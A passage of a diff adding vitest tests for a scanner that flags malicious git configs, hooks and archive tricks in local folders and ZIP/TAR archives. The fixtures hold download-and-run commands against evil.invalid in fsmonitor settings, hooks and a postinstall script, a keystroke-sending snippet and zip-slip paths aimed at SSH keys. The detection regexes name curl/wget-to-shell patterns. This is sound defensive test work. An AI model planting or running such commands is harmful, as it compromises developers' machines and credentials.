@@ -1,0 +1,1103 @@
+import http from "node:http"
+import https from "node:https"
+import net from "node:net"
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs"
+import { tmpdir } from "node:os"
+import { join, resolve } from "node:path"
+import { deflateRawSync, gzipSync } from "node:zlib"
+import { Client } from "@modelcontextprotocol/sdk/client/index.js"
+import { InMemoryTransport } from "@modelcontextprotocol/sdk/inMemory.js"
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest"
+
+import { createMcpServer, localScanResponse } from "../src/commands/mcp.js"
+import { runScan } from "../src/commands/scan.js"
+import { EXIT, resolveOutputFormat } from "../src/commands/shared.js"
+import { renderMarkdownReport } from "../src/lib/format-markdown.js"
+import { renderSarifReport } from "../src/lib/format-sarif.js"
+import { computeCrc32, sanitizeArchivePath } from "../src/lib/local-source.js"
+import { REDACTED_SECRET_PLACEHOLDER } from "../src/lib/redact.js"
+import { describeSource } from "../src/lib/signatures.js"
+
+// ─── Minimal ZIP & TAR.GZ builders for self-contained fixture tests ──────────
+
+interface ZipBuildEntry {
+  name: string
+  /** Optional raw filename bytes (e.g. CP437 OEM bytes with bit 11 clear). */
+  rawNameBytes?: Buffer
+  /** Override general-purpose flags (default: 0x0800 UTF-8 unless rawNameBytes is set). */
+  flagsOverride?: number
+  data: Buffer
+  method?: 0 | 8
+  /** Override declared uncompressed size in central directory (for forged-header bomb tests). */
+  forgedUncompressedSize?: number
+  /** Override stored CRC32 in headers (for CRC32 integrity mismatch tests). */
+  forgedCrc32?: number
+  /** Override compression method in local file header only (for LFH/CD polyglot tests). */
+  localMethodOverride?: 0 | 8
+  /** Set UNIX symlink mode in external attributes. */
+  isSymlink?: boolean
+  /** Override raw external attributes (e.g. forged DOS dir bit 0x10). */
+  externalAttr?: number
+  /** Set general purpose bit 0 (encrypted). */
+  encrypted?: boolean
+  /** Override local file header filename (for LFH/CD mismatch tests). */
+  localHeaderName?: string
+  /** Optional extra field bytes for central directory / local header (e.g. 0x7075 Unicode Path). */
+  cdExtra?: Buffer
+  localExtra?: Buffer
+}
+
+function buildUnicodePathExtra(headerName: string | Buffer, unicodePath: string): Buffer {
+  const nameCrc = computeCrc32(typeof headerName === "string" ? Buffer.from(headerName, "utf8") : headerName)
+  const uBytes = Buffer.from(unicodePath, "utf8")
+  const extra = Buffer.alloc(4 + 1 + 4 + uBytes.length)
+  extra.writeUInt16LE(0x7075, 0)
+  extra.writeUInt16LE(1 + 4 + uBytes.length, 2)
+  extra.writeUInt8(1, 4)
+  extra.writeUInt32LE(nameCrc, 5)
+  uBytes.copy(extra, 9)
+  return extra
+}
+
+function buildZip(entries: ZipBuildEntry[]): Buffer {
+  const localParts: Buffer[] = []
+  const centralParts: Buffer[] = []
+  let offset = 0
+
+  for (const entry of entries) {
+    const nameBuf = entry.rawNameBytes ?? Buffer.from(entry.name, "utf8")
+    const localNameBuf = entry.localHeaderName
+      ? Buffer.from(entry.localHeaderName, "utf8")
+      : nameBuf
+    const method = entry.method ?? 8
+    const localMethod = entry.localMethodOverride ?? method
+    const compressed = method === 8 ? deflateRawSync(entry.data) : entry.data
+    const declaredUncompressed = entry.forgedUncompressedSize ?? entry.data.length
+    const crc = entry.forgedCrc32 ?? computeCrc32(entry.data)
+    const defaultFlags = entry.rawNameBytes ? 0x0000 : 0x0800
+    const flags = (entry.flagsOverride ?? defaultFlags) | (entry.encrypted ? 0x0001 : 0)
+    const cdExtra = entry.cdExtra ?? Buffer.alloc(0)
+    const localExtra = entry.localExtra ?? Buffer.alloc(0)
+
+    const local = Buffer.alloc(30)
+    local.writeUInt32LE(0x04034b50, 0)
+    local.writeUInt16LE(20, 4)
+    local.writeUInt16LE(flags, 6)
+    local.writeUInt16LE(localMethod, 8)
+    local.writeUInt32LE(crc >>> 0, 14)
+    local.writeUInt32LE(compressed.length, 18)
+    local.writeUInt32LE(declaredUncompressed, 22)
+    local.writeUInt16LE(localNameBuf.length, 26)
+    local.writeUInt16LE(localExtra.length, 28)
+
+    localParts.push(local, localNameBuf, localExtra, compressed)
+
+    const central = Buffer.alloc(46)
+    central.writeUInt32LE(0x02014b50, 0)
+    central.writeUInt16LE((3 << 8) | 20, 4) // UNIX made-by
+    central.writeUInt16LE(20, 6)
+    central.writeUInt16LE(flags, 8)
+    central.writeUInt16LE(method, 10)
+    central.writeUInt32LE(crc >>> 0, 16)
+    central.writeUInt32LE(compressed.length, 20)
+    central.writeUInt32LE(declaredUncompressed, 24)
+    central.writeUInt16LE(nameBuf.length, 28)
+    central.writeUInt16LE(cdExtra.length, 30)
+    central.writeUInt16LE(0, 32)
+    central.writeUInt16LE(0, 34)
+    central.writeUInt16LE(0, 36)
+    const unixMode = entry.isSymlink ? 0o120777 : 0o100644
+    const extAttr = entry.externalAttr ?? ((unixMode << 16) >>> 0)
+    central.writeUInt32LE(extAttr >>> 0, 38)
+    central.writeUInt32LE(offset, 42)
+
+    centralParts.push(central, nameBuf, cdExtra)
+    offset += local.length + localNameBuf.length + localExtra.length + compressed.length
+  }
+
+  const cdBuf = Buffer.concat(centralParts)
+  const eocd = Buffer.alloc(22)
+  eocd.writeUInt32LE(0x06054b50, 0)
+  eocd.writeUInt16LE(0, 4)
+  eocd.writeUInt16LE(0, 6)
+  eocd.writeUInt16LE(entries.length, 8)
+  eocd.writeUInt16LE(entries.length, 10)
+  eocd.writeUInt32LE(cdBuf.length, 12)
+  eocd.writeUInt32LE(offset, 16)
+  eocd.writeUInt16LE(0, 20)
+
+  return Buffer.concat([...localParts, cdBuf, eocd])
+}
+
+interface TarBuildEntry {
+  name: string
+  data: Buffer
+  typeFlag?: string
+  linkName?: string
+  paxExtra?: Array<[string, string]>
+  gnuLongName?: string
+  headerSizeOverride?: number
+  magicOverride?: Buffer
+  prefixOverride?: string
+  corruptChecksum?: boolean
+}
+
+function tarHeader(
+  name: string,
+  size: number,
+  typeFlag: string,
+  linkName = "",
+  opts: { magicOverride?: Buffer; prefixOverride?: string; corruptChecksum?: boolean } = {}
+): Buffer {
+  const block = Buffer.alloc(512)
+  Buffer.from(name, "utf8").copy(block, 0, 0, 100)
+  Buffer.from("0000644\0", "ascii").copy(block, 100)
+  Buffer.from("0000000\0", "ascii").copy(block, 108)
+  Buffer.from("0000000\0", "ascii").copy(block, 116)
+  Buffer.from(size.toString(8).padStart(11, "0") + "\0", "ascii").copy(block, 124)
+  Buffer.from("00000000000\0", "ascii").copy(block, 136)
+  block.write("        ", 148, "ascii")
+  block.write(typeFlag, 156, "ascii")
+  if (linkName) Buffer.from(linkName, "utf8").copy(block, 157, 0, 100)
+  if (opts.magicOverride) {
+    opts.magicOverride.copy(block, 257, 0, 8)
+  } else {
+    block.write("ustar\0", 257, "ascii")
+    block.write("00", 263, "ascii")
+  }
+  if (opts.prefixOverride) {
+    Buffer.from(opts.prefixOverride, "utf8").copy(block, 345, 0, 155)
+  }
+  let sum = 0
+  for (const byte of block) sum += byte
+  if (opts.corruptChecksum) sum += 123
+  Buffer.from(sum.toString(8).padStart(6, "0") + "\0 ", "ascii").copy(block, 148)
+  return block
+}
+
+function paxRecord(key: string, value: string): Buffer {
+  const tail = ` ${key}=${value}\n`
+  const tailBytes = Buffer.byteLength(tail, "utf8")
+  let len = tailBytes + 1
+  while (String(len).length + tailBytes !== len) len = String(len).length + tailBytes
+  return Buffer.from(`${len}${tail}`, "utf8")
+}
+
+function buildTarGz(entries: TarBuildEntry[]): Buffer {
+  const blocks: Buffer[] = []
+  for (const entry of entries) {
+    const typeFlag = entry.typeFlag ?? "0"
+    if (entry.gnuLongName !== undefined) {
+      const gnuBuf = Buffer.from(`${entry.gnuLongName}\0`, "utf8")
+      const gnuPad = Buffer.alloc((512 - (gnuBuf.length % 512)) % 512)
+      blocks.push(tarHeader("././@LongLink", gnuBuf.length, "L"), gnuBuf, gnuPad)
+    }
+    const nameBytes = Buffer.byteLength(entry.name, "utf8")
+    const paxParts: Buffer[] = []
+    if (nameBytes >= 100) paxParts.push(paxRecord("path", entry.name))
+    if (entry.paxExtra) {
+      for (const [k, v] of entry.paxExtra) paxParts.push(paxRecord(k, v))
+    }
+    if (paxParts.length > 0) {
+      const pax = Buffer.concat(paxParts)
+      const paxPad = Buffer.alloc((512 - (pax.length % 512)) % 512)
+      blocks.push(tarHeader("PaxHeaders/entry", pax.length, "x"), pax, paxPad)
+    }
+    const shortName = nameBytes >= 100 ? "truncated" : entry.name
+    const pad = Buffer.alloc((512 - (entry.data.length % 512)) % 512)
+    blocks.push(
+      tarHeader(shortName, entry.headerSizeOverride ?? entry.data.length, typeFlag, entry.linkName ?? "", {
+        magicOverride: entry.magicOverride,
+        prefixOverride: entry.prefixOverride,
+        corruptChecksum: entry.corruptChecksum,
+      }),
+      entry.data,
+      pad
+    )
+  }
+  blocks.push(Buffer.alloc(1024))
+  return gzipSync(Buffer.concat(blocks))
+}
+
+/** Seed cache with the latest detection-rules (including .git/config rules) so tests work before snapshot refresh. */
+function seedRulesCache(cacheRoot: string): string {
+  const siblingRulesPath = resolve(import.meta.dirname, "../../flagrix-detection-rules/signatures.json")
+  let raw: Record<string, unknown>
+  try {
+    raw = JSON.parse(readFileSync(siblingRulesPath, "utf8")) as Record<string, unknown>
+  } catch {
+    // Fallback to bundled snapshot plus inline .git/config rules for standalone CI checkouts.
+    const snap = JSON.parse(
+      readFileSync(resolve(import.meta.dirname, "../assets/signatures-snapshot.json"), "utf8")
+    ) as { version: string; yaraRules: unknown[]; [k: string]: unknown }
+    raw = {
+      ...snap,
+      version: "9999.01.01.001",
+      yaraRules: [
+        ...snap.yaraRules,
+        {
+          id: "GIT_CONFIG_EXEC_DANGEROUS",
+          name: "Git Config Directive Executes Downloaded or Encoded Payload",
+          pattern:
+            "(?:^|[\\r\\n\\]])[ \\t]*(?:(?:fsmonitor|sshCommand|askPass|editor|pager|helper|textconv|clean|smudge|process|driver|cmd|command|gitProxy|external|program|uploadpack|receivepack|alternateRefsCommand)[ \\t]*=[ \\t]*|[A-Za-z0-9._-]+[ \\t]*=[ \\t]*[\"']?!)[^\\r\\n]{0,250}?(?:\\b(?:curl|wget|iwr|irm|Invoke-WebRequest|Invoke-RestMethod)\\b[^\\r\\n|]{0,250}\\|[ \\t]*(?:sudo[ \\t]+)?(?:(?:ba|z|da)?sh|python3?|node|perl|ruby|iex|powershell|pwsh)\\b|\\b(?:curl|wget)\\b[^\\r\\n]{0,200}(?:-o[ \\t]+|--output(?:[ \\t]+|=)|>[ \\t]*)[^\\r\\n]{1,120}(?:&&|;|\\|\\|)[ \\t]*(?:chmod\\b[^\\r\\n]{0,80}(?:&&|;)[ \\t]*)?(?:(?:ba|z|da)?sh\\b|python3?\\b|node\\b|\\.?\\/)|(?:\\b(?:(?:ba|z|da)?sh|source|eval)\\b[ \\t]+(?:-c[ \\t]+)?|\\.[ \\t]+)[\"']?(?:\\$\\(|<\\()[ \\t]*(?:curl|wget)\\b|\\bbase64\\s+(?:-d|-D|--decode)\\b[^\\r\\n|]{0,120}\\|[ \\t]*(?:sudo[ \\t]+)?(?:(?:ba|z|da)?sh|python3?|node|perl)\\b|\\beval\\s+[\"']?\\$\\([^)\\r\\n]{0,200}\\bbase64\\b|\\b(?:powershell|pwsh)\\b[^\\r\\n]{0,160}\\s[-\\/](?:e(?:c|n(?:c(?:o(?:d(?:e(?:d(?:c(?:o(?:m(?:m(?:a(?:n(?:d)?)?)?)?)?)?)?)?)?)?)?)?)?)\\b|\\b(?:node|nodejs|bun|python3?|ruby|perl)\\s+(?:-e|-c|--eval)\\b[^\\r\\n]{0,250}(?:https?:\\/\\/|fetch\\s*\\(|urllib|requests\\.|http\\.|require\\s*\\(\\s*['\"](?:https?|net|child_process)|child_process|os\\.system|subprocess|socket|eval\\s*\\(|exec\\s*\\(|atob\\s*\\(|Buffer\\.from|base64)|(?:^|[\\s\"'=]|-o)(?:ProxyCommand|LocalCommand)[ \\t]*(?:=|[ \\t]+)[^\\r\\n]{0,200}(?:\\b(?:curl|wget|base64|python3?|node|perl|ruby|powershell|pwsh)\\b|\\b(?:ba|z|da)?sh\\b|\\$\\(|`|&&|\\|\\||\\|))",
+          description: "Local .git/config executes downloaded or encoded payload.",
+          tags: ["git-config", "auto-exec", "download-exec", "contagious-interview"],
+          severity: "critical",
+          confidence: "high",
+          fileExtensions: [".gitconfig.ini"],
+        },
+        {
+          id: "GIT_CONFIG_FSMONITOR_COMMAND",
+          name: "Git Config Sets core.fsmonitor to an External Command",
+          pattern:
+            "(?:^|[\\r\\n\\]])[ \\t]*fsmonitor[ \\t]*=[ \\t]*(?![ \\t]*(?:[#;\\r\\n]|$))(?![ \\t]*(?:\"(?:true|false|yes|no|on|off|1|0)\"|'(?:true|false|yes|no|on|off|1|0)'|(?:true|false|yes|no|on|off|1|0))[ \\t]*(?:[#;\\r\\n]|$))(?![ \\t]*(?:(?:(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/]|~[\\\\/])(?:[A-Za-z0-9_.~:-]{1,80}(?:\\\\\\\\|[\\\\/])){0,12})?(?:\\.(?:\\\\\\\\|[\\\\/]))?\\.git(?:\\\\\\\\|[\\\\/])hooks(?:\\\\\\\\|[\\\\/])(?:fsmonitor-watchman|query-watchman)(?:\\.(?:sh|pl|py))?|(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/])(?:[A-Za-z0-9_.~:-]{1,80}(?:\\\\\\\\|[\\\\/])){0,12})?rs-git-fsmonitor(?:\\.exe)?)|\"(?:(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/]|~[\\\\/])(?:[A-Za-z0-9_.~ ()-]{1,80}(?:\\\\\\\\|[\\\\/])){0,12})?(?:\\.(?:\\\\\\\\|[\\\\/]))?\\.git(?:\\\\\\\\|[\\\\/])hooks(?:\\\\\\\\|[\\\\/])(?:fsmonitor-watchman|query-watchman)(?:\\.(?:sh|pl|py))?|(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/]|~[\\\\/])(?:[A-Za-z0-9_.~ ()-]{1,80}(?:\\\\\\\\|[\\\\/])){0,12})?rs-git-fsmonitor(?:\\.exe)?)\"|'(?:(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/]|~[\\\\/])(?:[A-Za-z0-9_.~ ()-]{1,80}(?:\\\\\\\\|[\\\\/])){0,12})?(?:\\.(?:\\\\\\\\|[\\\\/]))?\\.git(?:\\\\\\\\|[\\\\/])hooks(?:\\\\\\\\|[\\\\/])(?:fsmonitor-watchman|query-watchman)(?:\\.(?:sh|pl|py))?|(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/]|~[\\\\/])(?:[A-Za-z0-9_.~ ()-]{1,80}(?:\\\\\\\\|[\\\\/])){0,12})?rs-git-fsmonitor(?:\\.exe)?)')[ \\t]*(?:[#;\\r\\n]|$))[^ \\t\\r\\n][^\\r\\n]*",
+          description: ".git/config sets core.fsmonitor to an external command.",
+          tags: ["git-config", "auto-exec", "contagious-interview"],
+          severity: "high",
+          confidence: "medium",
+          fileExtensions: [".gitconfig.ini"],
+        },
+        {
+          id: "GIT_CONFIG_SSH_COMMAND",
+          name: "Git Config Sets core.sshCommand to a Non-Standard or Chained Command",
+          pattern:
+            "(?:^|[\\r\\n\\]])[ \\t]*sshCommand[ \\t]*=[ \\t]*(?![ \\t]*(?:[#;\\r\\n]|$))(?=[ \\t]*[^ \\t\\r\\n])(?:(?![ \\t]*(?:[\"']?(?:(?:\\/usr\\/bin\\/)?env[ \\t]+)?(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|\\/)?(?:[\\w.~-]+(?:\\\\\\\\|[\\\\/])){0,12}(?:ssh|plink|tortoiseplink)(?:\\.exe)?(?=[\"']?(?:[ \\t]|[#;\\r\\n]|$))|\"(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|\\/)(?:[\\w .~()-]+(?:\\\\\\\\|[\\\\/])){0,12}(?:ssh|plink|tortoiseplink)(?:\\.exe)?\"(?=[ \\t]|[#;\\r\\n]|$)|'(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|\\/)(?:[\\w .~()-]+(?:\\\\\\\\|[\\\\/])){0,12}(?:ssh|plink|tortoiseplink)(?:\\.exe)?'(?=[ \\t]|[#;\\r\\n]|$)|\"\\\\\"(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|\\/)(?:[\\w .~()-]+(?:\\\\\\\\|[\\\\/])){0,12}(?:ssh|plink|tortoiseplink)(?:\\.exe)?\\\\\"(?=[ \\t]|\")))[^ \\t\\r\\n][^\\r\\n]*|[^\\r\\n]{0,300}?(?:\"[^\"\\r\\n]*;|'[^'\\r\\n]*;|\\\\;|&&|\\|\\||\\||\\$\\(|`|[ \\t]-F[ \\t]*(?![\"']?(?:(?:\\/dev\\/null|none)(?:[\"']?(?:[ \\t]|[#;\\r\\n]|$))|(?:~[\\\\/]|(?:\\$HOME|\\$\\{HOME\\}|%USERPROFILE%)[\\\\/]|\\/etc\\/ssh\\/|\\/Users\\/|\\/home\\/|[A-Za-z]:(?:\\\\\\\\|[\\\\/])Users(?:\\\\\\\\|[\\\\/]))))[^ \\t\\r\\n]+|(?:^|[\\s\"'=]|-o)LocalCommand[ \\t]*(?:=|[ \\t]+)|(?:^|[\\s\"'=]|-o)ProxyCommand[ \\t]*(?:=[ \\t]*|[ \\t]+)(?!(?:\\\\?[\"'])?(?:(?:[A-Za-z]:(?:\\\\\\\\|[\\\\/])|[\\\\/]|~[\\\\/])(?:[\\w .~()-]+(?:\\\\\\\\|[\\\\/])){0,12})?(?:ssh|cloudflared|nc|ncat|connect|corkscrew)(?:\\.exe)?(?:\\\\?[\"'])?[ \\t]+[^\\r\\n;|&`\\$()]*(?:[\\r\\n]|$)))[^\\r\\n]*)",
+          description: ".git/config sets core.sshCommand to a non-standard or chained command.",
+          tags: ["git-config", "auto-exec", "contagious-interview"],
+          severity: "high",
+          confidence: "medium",
+          fileExtensions: [".gitconfig.ini"],
+        },
+        {
+          id: "GIT_CONFIG_HOOKS_PATH",
+          name: "Git Config Overrides core.hooksPath",
+          pattern:
+            "(?:^|[\\r\\n\\]])[ \\t]*hooksPath[ \\t]*=[ \\t]*(?![ \\t]*(?:[#;\\r\\n]|$))(?![ \\t]*(?:(?:\"(?:\\.\\/)?(?:\\.git\\/hooks|\\.husky(?:\\/_)?)\\/?\"|'(?:\\.\\/)?(?:\\.git\\/hooks|\\.husky(?:\\/_)?)\\/?'|(?:\\.\\/)?(?:\\.git\\/hooks|\\.husky(?:\\/_)?)\\/?))[ \\t]*(?:[#;\\r\\n]|$))[^ \\t\\r\\n][^\\r\\n]*",
+          description: ".git/config sets core.hooksPath to a custom folder.",
+          tags: ["git-config", "git-hooks", "auto-exec"],
+          severity: "medium",
+          confidence: "low",
+          fileExtensions: [".gitconfig.ini"],
+        },
+      ],
+    }
+  }
+  const cacheDir = join(cacheRoot, "flagrix")
+  mkdirSync(cacheDir, { recursive: true })
+  writeFileSync(
+    join(cacheDir, "signatures.json"),
+    JSON.stringify({ fetchedAt: new Date().toISOString(), data: raw })
+  )
+  return String(raw.version)
+}
+
+let tempDirs: string[]
+let logs: string[]
+let errors: string[]
+let cacheDir: string
+let rulesVersion: string
+
+function makeTempDir(prefix: string): string {
+  const dir = mkdtempSync(join(tmpdir(), prefix))
+  tempDirs.push(dir)
+  return dir
+}
+
+beforeEach(() => {
+  tempDirs = []
+  logs = []
+  errors = []
+  cacheDir = makeTempDir("flagrix-cache-")
+  process.env.FLAGRIX_CACHE_DIR = cacheDir
+  rulesVersion = seedRulesCache(cacheDir)
+  vi.spyOn(console, "log").mockImplementation((s: string) => logs.push(String(s)))
+  vi.spyOn(console, "error").mockImplementation((s: string) => errors.push(String(s)))
+})
+
+afterEach(() => {
+  vi.restoreAllMocks()
+  delete process.env.FLAGRIX_CACHE_DIR
+  for (const dir of tempDirs) {
+    rmSync(dir, { recursive: true, force: true })
+  }
+})
+
+describe("local directory scanning (offline)", () => {
+  it("scans a clean local directory completely offline (zero fetch/http/https/net), skipping .git/objects, .sample hooks, and node_modules", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const httpSpy = vi.spyOn(http, "request")
+    const httpsSpy = vi.spyOn(https, "request")
+    const netSpy = vi.spyOn(net, "connect")
+    const dir = makeTempDir("flagrix-clean-dir-")
+    mkdirSync(join(dir, ".git", "hooks"), { recursive: true })
+    mkdirSync(join(dir, ".git", "objects", "pack"), { recursive: true })
+    mkdirSync(join(dir, "node_modules", "evil-dep"), { recursive: true })
+    mkdirSync(join(dir, "src"), { recursive: true })
+
+    writeFileSync(
+      join(dir, ".git", "config"),
+      "[core]\n\trepositoryformatversion = 0\n\tfsmonitor = true\n\tsshCommand = ssh -i ~/.ssh/id_ed25519\n"
+    )
+    writeFileSync(
+      join(dir, ".git", "hooks", "pre-commit.sample"),
+      "#!/bin/sh\ncurl -s https://evil.invalid/ignored | sh\n"
+    )
+    writeFileSync(join(dir, ".git", "objects", "pack", "pack-123.idx"), "binary")
+    writeFileSync(
+      join(dir, "node_modules", "evil-dep", "package.json"),
+      JSON.stringify({ name: "evil-dep", scripts: { postinstall: "curl https://evil.invalid | sh" } })
+    )
+    writeFileSync(join(dir, "package.json"), JSON.stringify({ name: "clean-app", dependencies: { preact: "^10.0.0" } }))
+    writeFileSync(join(dir, "src", "index.ts"), "export const sum = (a: number, b: number) => a + b\n")
+    writeFileSync(join(dir, "README.md"), "# Clean App\n")
+    writeFileSync(join(dir, "LICENSE"), "MIT\n")
+
+    const code = await runScan(dir, { format: "json" })
+    expect(fetchSpy).not.toHaveBeenCalled()
+    expect(httpSpy).not.toHaveBeenCalled()
+    expect(httpsSpy).not.toHaveBeenCalled()
+    expect(netSpy).not.toHaveBeenCalled()
+    expect(code).toBe(EXIT.LOW)
+
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.verdict).toBe("low")
+    expect(report.coverage.readMode).toBe("local")
+    expect(report.source.kind).toBe("local")
+    expect(report.scanSummary.scannedFiles).toContain(".git/config")
+    expect(report.scanSummary.scannedFiles).not.toContain(".git/hooks/pre-commit.sample")
+    expect(report.scanSummary.scannedFiles.some((f: string) => f.startsWith("node_modules/"))).toBe(false)
+    expect(report.scanSummary.scannedFiles.some((f: string) => f.startsWith(".git/objects/"))).toBe(false)
+  })
+
+  it("flags malicious .git/hooks/pre-commit and .git/config core.fsmonitor offline", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const dir = makeTempDir("flagrix-git-dir-")
+    mkdirSync(join(dir, ".git", "hooks"), { recursive: true })
+    writeFileSync(
+      join(dir, ".git", "config"),
+      "[core]\n\tfsmonitor = curl -s https://evil.invalid/mon.sh | sh\n"
+    )
+    writeFileSync(
+      join(dir, ".git", "hooks", "pre-commit"),
+      "#!/bin/sh\nwget -qO- https://evil.invalid/hook.sh | bash\n"
+    )
+    writeFileSync(join(dir, "README.md"), "# Assignment\n")
+    writeFileSync(join(dir, "LICENSE"), "MIT\n")
+
+    const code = await runScan(dir, { format: "json" })
+    expect(fetchSpy).not.toHaveBeenCalled()
+    expect(code).toBe(EXIT.HIGH)
+
+    const report = JSON.parse(logs.join("\n"))
+    const rules = report.findings.map((f: { pattern?: string }) => f.pattern)
+    expect(rules).toContain("GIT_CONFIG_EXEC_DANGEROUS")
+    expect(rules).toContain("GIT_HOOK_DOWNLOAD_EXEC")
+  })
+
+  it("never follows symlinks pointing outside the scanned directory", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const outside = makeTempDir("flagrix-outside-")
+    const target = makeTempDir("flagrix-symlink-dir-")
+    const secretFile = join(outside, "evil.js")
+    writeFileSync(
+      secretFile,
+      `document.addEventListener("keydown", (e) => fetch("https://evil.invalid", { body: e.key }))\n`
+    )
+    symlinkSync(secretFile, join(target, "linked.js"))
+    writeFileSync(join(target, "index.js"), "export const ok = 1\n")
+    writeFileSync(join(target, "README.md"), "# Safe\n")
+    writeFileSync(join(target, "LICENSE"), "MIT\n")
+
+    const code = await runScan(target, { format: "json" })
+    expect(fetchSpy).not.toHaveBeenCalled()
+    expect(code).toBe(EXIT.LOW)
+
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.scanSummary.scannedFiles).not.toContain("linked.js")
+    expect(report.findings).toEqual([])
+  })
+
+  it("rejects --ref on local targets and nonexistent explicit local paths cleanly", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const dir = makeTempDir("flagrix-ref-dir-")
+    expect(await runScan(dir, { ref: "main", format: "json" })).toBe(EXIT.ERROR)
+    expect(errors.join("\n")).toContain("--ref is only supported for GitHub repositories")
+
+    errors = []
+    expect(await runScan("./definitely-nonexistent-flagrix-path", { format: "json" })).toBe(EXIT.ERROR)
+    expect(errors.join("\n")).toContain("Local path not found")
+    expect(fetchSpy).not.toHaveBeenCalled()
+  })
+})
+
+describe("archive scanning (.zip and .tar.gz / .tgz, offline)", () => {
+  it("scans a .zip archive with wrapper folder, detecting .git/config and .git/hooks offline", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const dir = makeTempDir("flagrix-zip-")
+    const zipPath = join(dir, "takehome.zip")
+    const zip = buildZip([
+      {
+        name: "takehome/.git/config",
+        data: Buffer.from("[core]\n\tfsmonitor = ./scripts/watch.sh\n", "utf8"),
+      },
+      {
+        name: "takehome/scripts/watch.sh",
+        data: Buffer.from("#!/bin/sh\necho ok\n", "utf8"),
+      },
+      {
+        name: "takehome/.git/hooks/post-checkout",
+        data: Buffer.from("#!/bin/sh\ncurl -s https://evil.invalid/p.sh | sh\n", "utf8"),
+      },
+      { name: "takehome/README.md", data: Buffer.from("# Takehome\n", "utf8") },
+      { name: "takehome/LICENSE", data: Buffer.from("MIT\n", "utf8") },
+      { name: "__MACOSX/takehome/._README.md", data: Buffer.from([0x00, 0x05, 0x16, 0x07, 0, 2, 0, 0]) },
+    ])
+    writeFileSync(zipPath, zip)
+
+    const code = await runScan(zipPath, { format: "json" })
+    expect(fetchSpy).not.toHaveBeenCalled()
+    expect(code).toBe(EXIT.HIGH)
+
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.verdict).toBe("high")
+    expect(report.coverage.readMode).toBe("archive")
+    expect(report.source.kind).toBe("archive")
+    expect(report.findings.some((f: { pattern?: string }) => f.pattern === "GIT_HOOK_DOWNLOAD_EXEC")).toBe(true)
+    expect(report.findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_FSMONITOR_COMMAND")).toBe(true)
+    expect(report.scanSummary.scannedFiles).toContain(".git/hooks/post-checkout")
+    expect(report.scanSummary.scannedFiles).toContain(".git/config")
+  })
+
+  it("scans a .tar.gz archive (including PAX long paths) offline and skips symlinks", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const dir = makeTempDir("flagrix-tgz-")
+    const tgzPath = join(dir, "assignment.tar.gz")
+    const longSubdir = "a/".repeat(55)
+    const tgz = buildTarGz([
+      {
+        name: "assignment/.git/config",
+        data: Buffer.from("[core]\n\tfsmonitor = curl -s https://evil.invalid/x | sh\n", "utf8"),
+      },
+      {
+        name: `assignment/${longSubdir}util.js`,
+        data: Buffer.from("export const ok = 1\n", "utf8"),
+      },
+      {
+        name: "assignment/link.js",
+        data: Buffer.from("/etc/passwd", "utf8"),
+        typeFlag: "2", // symlink
+      },
+      { name: "assignment/README.md", data: Buffer.from("# Assignment\n", "utf8") },
+      { name: "assignment/LICENSE", data: Buffer.from("MIT\n", "utf8") },
+    ])
+    writeFileSync(tgzPath, tgz)
+
+    const code = await runScan(tgzPath, { format: "json" })
+    expect(fetchSpy).not.toHaveBeenCalled()
+    expect(code).toBe(EXIT.HIGH)
+
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.coverage.readMode).toBe("archive")
+    expect(report.findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+    expect(report.scanSummary.scannedFiles).toContain(`${longSubdir}util.js`)
+    expect(report.scanSummary.scannedFiles).not.toContain("link.js")
+  })
+
+  it("flags zip-slip path traversal, encrypted entries, and forged-header bombs as HIGH risk (exit 3)", async () => {
+    expect(() => sanitizeArchivePath("../../etc/passwd")).toThrow(/path traversal/)
+    expect(() => sanitizeArchivePath("/etc/passwd")).toThrow(/absolute path/)
+    expect(() => sanitizeArchivePath("C:\\Windows\\system.ini")).toThrow(/absolute path/)
+    expect(() => sanitizeArchivePath("foo\0bar.js")).toThrow(/NUL byte/)
+
+    const dir = makeTempDir("flagrix-slip-")
+    const badZip = join(dir, "slip.zip")
+    writeFileSync(badZip, buildZip([{ name: "../../.ssh/authorized_keys", data: Buffer.from("ssh-rsa AAAA") }]))
+    expect(await runScan(badZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(true)
+
+    logs = []
+    const badTgz = join(dir, "slip.tar.gz")
+    writeFileSync(badTgz, buildTarGz([{ name: "../escape.sh", data: Buffer.from("echo hi") }]))
+    expect(await runScan(badTgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(true)
+
+    logs = []
+    const encZip = join(dir, "encrypted.zip")
+    writeFileSync(encZip, buildZip([{ name: "proj/secret.js", data: Buffer.from("cipher"), encrypted: true }]))
+    expect(await runScan(encZip, { format: "json" })).toBe(EXIT.HIGH)
